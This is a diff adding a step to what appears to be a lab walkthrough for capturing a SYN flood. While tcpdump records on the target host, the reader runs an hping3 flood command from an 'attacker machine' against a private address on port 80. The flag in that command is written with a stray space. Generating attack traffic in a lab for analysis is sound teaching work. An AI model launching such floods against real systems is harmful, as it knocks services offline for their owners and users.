@@ -25,3 +25,9 @@ After starting apache, the host is ready to collect the packet capture - tcpdump
 
 `tcpdump -w synflood.pcap`
 
+Now that the host is capturing packets, we'll issue our syn flood from the attacker machine:
+
+`hping3 -S --flood - p 80 10.0.0.151`
+
+![synfloodsend](https://github.com/user-attachments/assets/6a28c6ee-7696-4bd1-b0a2-c99d08559b88)
+
